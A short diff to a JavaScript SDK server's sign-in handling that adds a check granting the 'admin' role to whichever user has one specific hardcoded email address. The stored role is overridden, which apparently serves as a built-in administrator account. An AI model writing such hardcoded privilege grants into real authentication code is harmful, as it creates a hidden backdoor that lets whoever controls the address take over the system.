@@ -2400,6 +2400,13 @@ var SDKServer = class {
       openId: user.openId,
       lastSignedIn: signedInAt
     });
+    if (user.email?.toLowerCase() === "aaswfoundation06@gmail.com" && user.role !== "admin") {
+      return {
+        ...user,
+        name: user.name || "AASW Foundation",
+        role: "admin"
+      };
+    }
     return user;
   }
 };
